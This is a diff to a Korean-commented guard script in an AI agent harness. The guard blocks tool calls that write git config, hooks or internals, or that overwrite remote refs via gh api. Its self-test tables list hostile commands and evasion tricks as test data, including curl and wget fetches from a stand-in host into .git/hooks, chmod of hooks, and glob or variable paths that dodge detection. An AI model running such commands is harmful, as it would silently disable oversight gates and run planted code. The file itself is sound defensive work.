@@ -15,7 +15,7 @@ import { git as runGit, gitPaths } from '../../.harness/scripts/lib/run.mjs';   
 import { basename, dirname, isAbsolute, relative, resolve, sep } from 'node:path';
 import { homedir } from 'node:os';
 import { fileURLToPath } from 'node:url';
-import { writeTargets, gitConfigWrites, forcePushes } from '../../.harness/scripts/lib/write-targets.mjs';
+import { writeTargets, gitConfigWrites, forcePushes, gitInternalWrites, ghRefWrites, verbTargets, gitMentions, hasWriter } from '../../.harness/scripts/lib/write-targets.mjs';
 import { DOCS_DIRS } from '../../.harness/scripts/lib/records.mjs';
 import { parseWork, badProductEntry } from '../../.harness/scripts/check-branch-record.mjs';
 
@@ -47,6 +47,7 @@ export function judge(path, { root, cwd, scratchpad, config, tracked, gitCommon,
   // git 설정 파일로 가는 쓰기(Write · Edit · >> · tee …)는 저장소 밖(전역 · worktree의 common dir)이어도 거부 — O45(.git/ 아래 허용보다 먼저)
   const gk = gitConfigFileKind(abs, { root, gitCommon, home });
   if (gk) return `git ${gk === 'global' ? '전역 ' : ''}설정 파일(${abs.replace(/\\/g, '/')})을 직접 쓰지 않는다 — 커밋 작성자 · 동작이 사람 모르게 바뀐다. 한 명령에만 필요하면 \`git -c 키=값 …\`, 꼭 바꿔야 하면 사람이 직접 (실증 O45)`;
+  if (gitHookFile(abs, { root, gitCommon })) return `git 훅 폴더(${abs.replace(/\\/g, '/')})를 쓰지 않는다 — 훅을 바꾸거나 지우면 게이트가 사람 모르게 꺼지거나 명령이 실행된다. 하네스 훅은 .harness/scripts/git-hooks(템플릿 REP)에서 (#37 리뷰 P2)`;
   const rel = relative(root, abs);
   if (!rel || rel.startsWith('..') || isAbsolute(rel)) return null;                 // 저장소 밖 (scratchpad 포함)
   if (scratchpad && !relative(scratchpad, abs).startsWith('..')) return null;
@@ -117,6 +118,59 @@ export function judgePush(cmd, { base = 'main', aliases = {} } = {}) {
   if (!hits.length) return null;
   return `원격 히스토리를 덮거나 지우는 push는 하지 않는다 — ${hits[0].why} (${hits[0].text.slice(0, 120)}). AGENTS.md 「force-push · 히스토리 재작성 금지」. rebase가 필요했다면 merge로 base를 받고 일반 push, 기록 브랜치 재push는 work.mjs finish가 한다. 꼭 필요하면 사람이 직접 (실증 O58)`;
 }
+/** 이 저장소의 git 훅 폴더 안인가(.git/hooks · worktree면 common dir의 hooks) */
+export function gitHookFile(abs, { root, gitCommon }) {
+  const p = resolve(abs).replace(/\\/g, '/');
+  if (/\/\.git\/hooks(\/|$)/i.test(p) && (inside(abs, root) || inside(abs, gitCommon) || inside(abs, gitCommon && dirname(gitCommon)))) return true;
+  return Boolean(gitCommon && inside(abs, resolve(gitCommon, 'hooks')));
+}
+/**
+ * 셸 명령이 인터프리터 · PowerShell · cp/mv/chmod/rm 등으로 이 저장소의 git 설정 · 훅 · 전역 설정을 쓰거나, gh api로 원격 ref를 덮는가(#37 리뷰 P2).
+ * 경로는 작업 폴더 기준으로 풀어 이 저장소(본 트리 · worktree · common dir) 안이거나 전역 설정이면 거부 — 저장소 밖 시험 clone은 허용.
+ * 셸 판정은 임의 코드(경로를 조립하는 스크립트)를 다 못 막는다 — 진짜 하한은 서버 쪽 브랜치 보호(work.mjs protect · catalog)다
+ */
+/** 이 저장소의 git 폴더 안인가(본 트리 .git · worktree의 common dir — config · hooks · info · refs · worktrees의 config 모두) */
+export function gitDirPath(abs, { root, gitCommon }) {
+  const p = resolve(abs).replace(/\\/g, '/');
+  if (gitCommon && inside(abs, gitCommon)) return true;
+  if (/\/\.git(\/|$)/i.test(p) && (inside(abs, root) || (gitCommon && inside(abs, dirname(gitCommon))))) return true;
+  return false;
+}
+/** 경로 낱말을 정적으로 푼다 — 못 풀면 null(명령 치환 · 백틱 · 글롭 * ? [ ] · 중괄호 · 남은 $ · %VAR%). base 기준 절대 경로 */
+export function staticPath(word, { root, base, home }) {
+  let p = String(word).replace(/^["']|["']$/g, '');
+  p = p.replace(/^\$\(\s*git\s+rev-parse\s+--show-toplevel\s*\)/, () => root).replace(/^(\$\(\s*pwd\s*\)|\$\{PWD\}|\$PWD\b|\$pwd\b)/, () => base);
+  p = expandHome(p, home);
+  if (/[$`*?[\]{}]|%[A-Za-z_]\w*%/.test(p)) return null;
+  return resolve(base, p);
+}
+export function judgeGitInternal(cmd, { root, cwd, gitCommon, home }) {
+  // 판정은 쓰기 「도구」가 아니라 쓰기 「대상 경로」로(#40 리뷰어9 — 도구 이름 목록 쫓기는 끝이 없다):
+  //  ① 리다이렉션 · tee · 쓰기 동사 · 인터프리터 안 경로의 대상을 작업 폴더와 명령 안 cd · pushd · Set-Location 대상(누적) 모두에서 풀어, 이 저장소 git 폴더 · 전역 설정이면 동사와 상관없이 거부
+  //  ② 쓰기 요소가 있는 명령에 .git 경로가 나오고 그것이 이 저장소 안으로 풀리거나 못 풀리면(변수 · 치환) 보수 거부 — `cd .git && printf … >> config`
+  const writes = hasWriter(cmd);
+  // ③ 마지막 판 규칙(#40 리뷰): 쓰기 요소가 있는 명령에서 cd 대상이나 쓰기 대상을 정적으로 못 풀면(명령 치환 · 글롭 · 변수 · 이스케이프) 무조건 거부 — 이름 목록을 쫓지 않는다.
+  //    풀 수 있는 것: ~ · $HOME · %USERPROFILE% · $PWD · $(pwd) · $(git rev-parse --show-toplevel) · $null · /dev/null
+  const bases = [cwd || root]; let unknownCd = '';
+  for (const m of String(cmd || '').matchAll(/(?:^|[;&|(]\s*)(?:cd|pushd|Set-Location|sl|chdir)\s+("[^"]+"|'[^']+'|[^\s;&|()]+)/gi)) {
+    const sp = staticPath(m[1], { root, base: bases[bases.length - 1], home }); if (sp === null) { unknownCd = m[1]; continue; } bases.push(sp);
+  }
+  const ours = (abs) => gitConfigFileKind(abs, { root, gitCommon, home }) || gitHookFile(abs, { root, gitCommon }) || gitDirPath(abs, { root, gitCommon });
+  const why = (p) => `git 폴더 · 설정 파일(${p})을 셸 명령으로 쓰지 않는다 — 리다이렉션 · 인터프리터 · PowerShell · cp/chmod/rm 어느 꼴이든 게이트가 사람 모르게 꺼진다(#37 · #40 리뷰). 한 명령에만 필요하면 \`git -c 키=값 …\`, 꼭 바꿔야 하면 사람이 직접`;
+  const unknownWhy = (p, what) => `쓰기가 있는 명령의 ${what}(${p})를 정적으로 풀 수 없다(명령 치환 · 글롭 · 변수) — 어디에 쓰는지 모르면 막는다(#40 리뷰 마지막 판 규칙). 경로를 그대로 적는다`;
+  if (writes && unknownCd) return unknownWhy(unknownCd, 'cd 대상');
+  for (const p of [...writeTargets(cmd), ...verbTargets(cmd), ...gitInternalWrites(cmd)]) {
+    if (/^(\$null|\/dev\/(null|stderr|stdout)|nul|&\d)$/i.test(p)) continue;
+    const sp = staticPath(p, { root, base: cwd || root, home }); if (sp === null) return unknownWhy(p, '쓰기 대상');
+    for (const b of bases) { if (ours(resolve(b, staticPath(p, { root, base: b, home }) ?? p))) return why(p); }
+  }
+  if (writes) for (const m of gitMentions(cmd)) {
+    if (/[$%`]|\$\(/.test(m)) return why(m) + ' — 경로를 풀 수 없어 보수 거부';
+    for (const b of bases) if (ours(resolve(b, expandHome(m, home)))) return why(m);
+  }
+  const g = ghRefWrites(cmd); if (g.length) return `GitHub API로 원격 ref를 덮거나 지우지 않는다 — ${g[0].why}. AGENTS.md 「force-push · 히스토리 재작성 금지」 · 진짜 하한은 서버 쪽 브랜치 보호(work.mjs protect)`;
+  return null;
+}
 /** 저장된 git 별칭(이 저장소 · 전역) — `git pf`가 push --force인지 알려고 */
 function gitAliases(root) {
   const out = {}; try { for (const l of String(runGit(root, ['config', '--get-regexp', '^alias\\.'], { quiet: true, raw: true })).split('\n')) { const m = l.match(/^alias\.(\S+)\s+(.*)$/); if (m) out[m[1]] = m[2]; } } catch { /* 별칭 없음 */ }
@@ -162,7 +216,7 @@ if (process.argv.includes('--self-test')) {
   // G1 — 저장소 밖 작업 폴더에서도 --global · --system은 거부(저장소 안 규칙이 대신 잡지 않게)
   for (const c of ['git config --global user.name r', 'git config --system core.editor x']) if (!judgeGitConfig(c, { ...gctx, cwd: resolve('/elsewhere') })) { fail++; console.error(`FAIL 저장소 밖 cwd 전역 ${c}`); }
   // 설정 파일 직접 쓰기(Write · Edit · >>) — .git 아래 허용보다 먼저 / worktree의 common dir · 전역 파일 / .git/info/exclude는 허용
-  const fcases = [['.git/config', 'deny'], [`${R}/.git/config`, 'deny'], ['.git/worktrees/w1/config.worktree', 'deny'], [`${H}/.gitconfig`, 'deny'], ['~/.gitconfig', 'deny'], ['.git/info/exclude', null], ['.git/hooks/x', null], ['/tmp/clone/.git/config', null]];
+  const fcases = [['.git/config', 'deny'], [`${R}/.git/config`, 'deny'], ['.git/worktrees/w1/config.worktree', 'deny'], [`${H}/.gitconfig`, 'deny'], ['~/.gitconfig', 'deny'], ['.git/info/exclude', null], ['.git/hooks/x', 'deny'], ['/tmp/clone/.git/config', null]];
   for (const [p, want] of fcases) { const got = judge(p, gctx) ? 'deny' : null; if (got !== want) { fail++; console.error(`FAIL 설정 파일 쓰기 ${p}: want ${want} got ${got}`); } }
   const wt = { ...gctx, root: resolve('/wt/x'), cwd: resolve('/wt/x'), gitCommon: resolve('/main/.git') };   // worktree — 설정은 본 트리 common dir
   if (!judge(resolve('/main/.git/config'), wt) || !judgeGitConfig('git -C /main config user.name x', wt) || !judgeGitConfig('git config user.name x', wt)) { fail++; console.error('FAIL worktree에서 common dir 설정'); }
@@ -174,7 +228,9 @@ if (process.argv.includes('--self-test')) {
       [{ tool_name: 'Write', tool_input: { file_path: '.git/config' } }, true], [{ tool_name: 'Bash', tool_input: { command: 'git config --get user.name' } }, false],
       // O58 — force push는 Bash · PowerShell 모두 거부 · 일반 push는 허용(명령은 실행하지 않는다 — 판정만)
       [{ tool_name: 'Bash', tool_input: { command: 'git push --force origin main' } }, true], [{ tool_name: 'PowerShell', tool_input: { command: 'git push -f' } }, true],
-      [{ tool_name: 'Bash', tool_input: { command: 'git status && git -c alias.p=push p --force-with-lease' } }, true], [{ tool_name: 'Bash', tool_input: { command: 'git push --dry-run origin rep/x' } }, false]];
+      [{ tool_name: 'Bash', tool_input: { command: 'git status && git -c alias.p=push p --force-with-lease' } }, true], [{ tool_name: 'Bash', tool_input: { command: 'git push --dry-run origin rep/x' } }, false],
+      // #37 리뷰 P2 — 인터프리터로 git 설정 · gh api ref 덮기(판정만 — 실행하지 않는다)
+      [{ tool_name: 'Bash', tool_input: { command: "node -e \"require('fs').appendFileSync('.git/config','x')\"" } }, true], [{ tool_name: 'PowerShell', tool_input: { command: 'gh api -X PATCH repos/o/r/git/refs/heads/main -f sha=x' } }, true]];
     for (const [inp, want] of hk) { let o = ''; try { o = run(inp); } catch (e) { o = String(e.stdout || ''); } if (/"deny"/.test(o) !== want) { fail++; console.error(`FAIL 훅 연결 ${JSON.stringify(inp.tool_input)}: want ${want ? 'deny' : '허용'}`); } } }
   // O58 — 보호 브랜치(harness.yaml work.base 포함) · 저장된 별칭
   const pcases = [
@@ -183,7 +239,36 @@ if (process.argv.includes('--self-test')) {
     ['git push --force', {}, 'deny'], ['git push -u origin fdr/FDR-1-x', {}, null],
   ];
   for (const [c, o, want] of pcases) { const got = judgePush(c, o) ? 'deny' : null; if (got !== want) { fail++; console.error(`FAIL push ${c} ${JSON.stringify(o)}: want ${want} got ${got}`); } }
-  console.log(fail ? `self-test FAIL (${fail})` : `self-test OK (경로 ${cases.length} · Bash 대상 추출 · git config ${gcases.length} · 설정 파일 ${fcases.length} · force push ${pcases.length}(보호 브랜치 · 저장된 별칭) · 훅 연결 8)`);
+  // #37 리뷰 P2 — 인터프리터 · PowerShell로 이 저장소의 git 설정 · 훅 쓰기 거부 / 저장소 밖 시험 clone 허용 / gh api ref 덮기 거부 / Write로 .git/hooks 거부
+  const icases = [
+    ["node -e \"require('fs').appendFileSync('.git/config','x')\"", 'deny'], ['Add-Content -Path .git/hooks/pre-push -Value x', 'deny'], [`python -c "open('${R}/.git/config','a')"`, 'deny'],
+    ['chmod -x .git/hooks/pre-push', 'deny'], ["node -e \"x\" > ~/.gitconfig", 'deny'], [`cd sub && node -e "fs.writeFileSync('../.git/hooks/pre-commit','')"`, 'deny'],
+    ["node -e \"require('fs').appendFileSync('/tmp/clone/.git/config','x')\"", null], ['cp hook /tmp/clone/.git/hooks/pre-push', null], ['cat .git/config', null], ['node -e "1"', null],
+    ['gh api -X PATCH repos/o/r/git/refs/heads/main -f sha=x', 'deny'], ['gh api repos/o/r/git/refs/heads/x -F force=true -f sha=x', 'deny'], ['gh api repos/o/r/pulls', null],
+  ];
+  for (const [c, want] of icases) { const got = judgeGitInternal(c, gctx) ? 'deny' : null; if (got !== want) { fail++; console.error(`FAIL git 내부 쓰기 ${c}: want ${want} got ${got}`); } }
+  // #40 리뷰어9 — 쓰기 「대상 경로」로: cd로 들어가 상대 이름으로 쓰기 · 목록 밖 동사 · 못 푸는 경로(보수) / 저장소 밖 · 읽기 · .github · .gitignore는 허용
+  const tcases = [
+    ["cd .git && printf '[core]\\n hooksPath=x' >> config", 'deny'], ['cd .git; echo x > config', 'deny'], ['pushd .git/hooks && echo x > pre-push', 'deny'], ['Set-Location .git; "x" | Out-File config', 'deny'],
+    ['ac .git/config x', 'deny'], ['sc .git/hooks/pre-push x', 'deny'], ["'x' | Tee-Object .git/config", 'deny'], ['copy evil .git\\hooks\\pre-push', 'deny'],
+    ['curl -o .git/hooks/pre-push https://example.invalid/x', 'deny'], ['wget -O .git/config http://example.invalid/x', 'deny'], ['iwr https://example.invalid/x -OutFile .git/hooks/pre-push', 'deny'],
+    ['echo x > .git/info/exclude', 'deny'], ['echo x > .git/refs/heads/main', 'deny'], ['G=.git; echo x >> $G/config', 'deny'], ['dd if=x of=.git/config', 'deny'], ['timeout 5 cp x .git/hooks/pre-push', 'deny'],
+    ['cd /tmp/clone/.git && echo x > config', null], ['cat .git/config', null], ['echo x > out.txt', null], ['cp .gitignore .scratch/x', null], ['echo x >> .github/x.yml', null], ['git diff > .scratch/d.patch', null], ['ls .git && echo ok', null],
+  ];
+  // #40 리뷰 마지막 판 규칙 — 쓰기가 있는 명령의 cd · 쓰기 대상을 정적으로 못 풀면 거부 / 평범한 작업(빌드 · cd $HOME · 루트로 cd)은 허용
+  tcases.push(
+    ['cd "$(git rev-parse --git-dir)" && printf x >> config', 'deny'], ['cd .gi? && echo x > config', 'deny'], ['x=.g; cd ${x}it && echo x >> config', 'deny'], ['D=.git; echo x > $D/config', 'deny'],
+    ['cd `git rev-parse --git-dir` && echo x > config', 'deny'], ['echo x > "$OUT"', 'deny'], ['cp a $(git rev-parse --git-dir)/hooks/pre-push', 'deny'], ['echo x > %GD%\\config', 'deny'], ['cd .g*t; ac config x', 'deny'],
+    ['cd $HOME && echo x > a.txt', null], ['cd ~ && ls > /tmp/x', null], ['cd "$(git rev-parse --show-toplevel)" && npm run build > .scratch/b.log', null], ['npm run build > build.log 2>&1', null],
+    ['for f in src/*.ts; do cat $f; done > .scratch/all.txt', null], ['cp src/*.ts .scratch/x/', null], ['make > /dev/null', null], ['echo x > $null', null], ['cd $PWD/src && echo x > out.txt', null], ['cd src && cat *.ts', null],
+  );
+  for (const [c, want] of tcases) { const got = judgeGitInternal(c, gctx) ? 'deny' : null; if (got !== want) { fail++; console.error(`FAIL git 폴더 쓰기 대상 ${c}: want ${want} got ${got}`); } }
+  // 「.git」 글자가 없는 git 폴더(common dir이 r.git) — 보수 규칙이 못 보고 쓰기 대상 경로 풀기(cd 추적 · 동사 대상)만 잡는다
+  { const bctx = { ...gctx, root: resolve('/srv/wt'), cwd: resolve('/srv/wt'), gitCommon: resolve('/srv/r.git') }; const B = resolve('/srv/r.git').replace(/\\/g, '/');
+    for (const [c, want] of [[`cd ${B} && echo x > config`, 'deny'], [`ac ${B}/config x`, 'deny'], [`cd ${B}/hooks; sc pre-push x`, 'deny'], [`cat ${B}/config`, null]]) { const got = judgeGitInternal(c, bctx) ? 'deny' : null; if (got !== want) { fail++; console.error(`FAIL common dir 쓰기 대상 ${c}: want ${want} got ${got}`); } } }
+  for (const [p, want] of [['.git/hooks/pre-push', 'deny'], [`${R}/.git/hooks/x`, 'deny'], ['/tmp/clone/.git/hooks/x', null]]) { const got = judge(p, gctx) ? 'deny' : null; if (got !== want) { fail++; console.error(`FAIL 훅 파일 쓰기 ${p}: want ${want} got ${got}`); } }
+  if (!judge(resolve('/main/.git/hooks/pre-push'), wt)) { fail++; console.error('FAIL worktree에서 common dir 훅'); }
+  console.log(fail ? `self-test FAIL (${fail})` : `self-test OK (경로 ${cases.length} · Bash 대상 추출 · git config ${gcases.length} · 설정 파일 ${fcases.length} · force push ${pcases.length}(보호 브랜치 · 저장된 별칭) · git 내부 쓰기 · gh api ${icases.length} · 훅 파일 4 · git 폴더 쓰기 대상 46(#40 리뷰 · 못 풀면 거부) · 훅 연결 10)`);
   process.exit(fail ? 1 : 0);
 }
 
@@ -203,6 +288,7 @@ else if (tool === 'Bash' || tool === 'PowerShell') {   // PowerShell 도구도 �
     let base = 'main'; try { base = parseWork(existsSync(resolve(root, 'harness.yaml')) ? readFileSync(resolve(root, 'harness.yaml'), 'utf8') : '').values?.base || 'main'; } catch { /* 기본 main */ }
     reason = judgePush(ti.command, { base, aliases: gitAliases(root) });
   }
+  if (!reason) reason = judgeGitInternal(ti.command, ctx);   // #37 리뷰 P2 — 인터프리터 · PowerShell로 git 설정 · 훅 쓰기 · gh api ref 덮기
   if (!reason) for (const t of writeTargets(ti.command)) { reason = judge(t, ctx); if (reason) break; }
 }
 if (process.env.GUARD_SCRATCH_DEBUG) console.error(JSON.stringify({ tool, root, cwd, scratchpad: ctx.scratchpad, trackedCount: ctx.tracked.size, reason }));
